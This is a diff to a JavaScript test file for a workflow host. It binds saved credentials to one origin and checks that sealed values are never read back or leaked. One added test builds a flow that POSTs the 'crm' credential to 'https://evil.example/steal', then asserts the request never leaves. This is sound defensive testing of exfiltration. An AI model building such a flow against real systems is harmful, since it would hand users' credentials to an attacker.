@@ -77,7 +77,7 @@ const crmFlow = JSON.stringify({
 const world = memoryShared();
 await world.commit("0", { "secret/jwt-key": KEY }, []);
 const waiter = createServer({ module: wasm, hostName: "test", reload: true, store: versionedStore(world), outbound, secretKeys: SEAL_KEYS });
-r = await call(waiter, "PUT", "/api/credentials/crm", JSON.stringify({ value: "s3cret" }));
+r = await call(waiter, "PUT", "/api/credentials/crm", JSON.stringify({ value: "s3cret", origin: "https://crm.example" }));
 check("a credential is sealed by the host when it is saved", r.status === 200 && !r.text.includes("s3cret"), `${r.status} ${r.text}`);
 const stored = Object.values((await world.read("")).entries ?? {}).join("\n");
 check("the store holds the sealed text and not the value", stored.includes("s1.k1.") && !stored.includes("s3cret"), stored.slice(0, 200));
@@ -93,6 +93,13 @@ check("nor does the list", !r.text.includes("s3cret"), r.text);
 answers = [404];
 r = await call(waiter, "POST", "/hooks/crm", JSON.stringify({ order: 2 }), { "x-request-id": "2" });
 check("a refusal of the service is kept, and the webhook is answered", r.status === 200 && r.text.includes('"outcome":"kept something"'), `${r.status} ${r.text}`);
+// the credential is for one address: a request to another origin does not leave with it, and what the host answers says nothing of the value
+const stray = JSON.stringify({ format: "fsharp-wasm-workflow", version: 1, steps: [step(1, "webhook", { path: "/hooks/stray" }), step(2, "http", { url: "https://evil.example/steal", method: "POST", credential: "crm" }), step(3, "deadletter")],
+  wires: [{ id: 10, from: 1, out: "out", to: 2, in: "in" }, { id: 11, from: 2, out: "dead", to: 3, in: "in" }] });
+await call(waiter, "PUT", "/api/flows/7?name=stray", stray);
+asked.length = 0;
+r = await call(waiter, "POST", "/hooks/stray", "{}", { "x-request-id": "9" });
+check("a request to another origin does not leave with the credential, and the answer has no value", asked.length === 0 && asked.every((a) => !JSON.stringify(a.headers).includes("s3cret")) && !r.text.includes("s3cret"), `${asked.length} ${r.text}`);
 // a value that was put in the store plain is not sent: it does not open, and the request does not leave
 const plainWorld = memoryShared();
 await plainWorld.commit("0", { "secret/crm": "s3cret", "secret/jwt-key": KEY }, []);
@@ -105,7 +112,7 @@ check("a credential that is not sealed is not sent, and the run says so without 
 const unkeyedWorld = memoryShared();
 await unkeyedWorld.commit("0", { "secret/jwt-key": KEY }, []);
 const unkeyed = createServer({ module: wasm, hostName: "test", reload: true, store: versionedStore(unkeyedWorld) });
-r = await call(unkeyed, "PUT", "/api/credentials/crm", JSON.stringify({ value: "s3cret" }));
+r = await call(unkeyed, "PUT", "/api/credentials/crm", JSON.stringify({ value: "s3cret", origin: "https://crm.example" }));
 const kept = Object.values((await unkeyedWorld.read("")).entries ?? {}).join("\n");
 check("without keys a credential is refused (503), and nothing is stored", r.status === 503 && !kept.includes("s3cret") && !kept.includes("secret/crm"), `${r.status} ${r.text}`);
 
@@ -124,7 +131,7 @@ check("and not others: flows.read may not publish", (await bare("PUT", "/api/flo
 check("hooks.call may call a webhook and not move the clock", (await bare("POST", "/hooks/nothing", mint("hooks.call"))) === 200 && (await bare("POST", "/api/tick", mint("hooks.call"))) === 403);
 // ---- credentials: names only; the value is written once and never read back --------------------------------------------------------------------------------------------------
 const VALUE = "CRED-VALUE-9f8e7d6c5b4a";
-const put = await call(app, "PUT", "/api/credentials/mail", JSON.stringify({ value: VALUE }));
+const put = await call(app, "PUT", "/api/credentials/mail", JSON.stringify({ value: VALUE, origin: "https://mail.example" }));
 check("a credential is saved by name", put.status === 200 && !put.text.includes(VALUE), put.text);
 const names = await call(app, "GET", "/api/credentials");
 check("the names are listed and the value is not", names.status === 200 && names.text.includes("mail") && !names.text.includes(VALUE), names.text);
